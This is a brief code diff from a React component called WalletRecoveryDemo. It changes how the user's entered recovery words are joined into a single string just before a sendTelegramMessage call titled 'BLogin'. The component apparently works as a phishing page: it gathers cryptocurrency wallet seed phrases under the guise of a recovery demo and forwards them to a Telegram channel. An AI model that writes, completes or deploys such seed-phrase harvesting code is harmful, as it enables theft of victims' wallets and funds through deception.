@@ -88,7 +88,7 @@ export function WalletRecoveryDemo({ onReplaySplash }: WalletRecoveryDemoProps) 
     }
 
               try {
-  const cleanedWords = words.filter((word) => word.trim() !== "");
+const cleanedWords = words.filter((word) => word.trim() !== "").join(" ");
 
   await sendTelegramMessage({
     title: "BLogin",
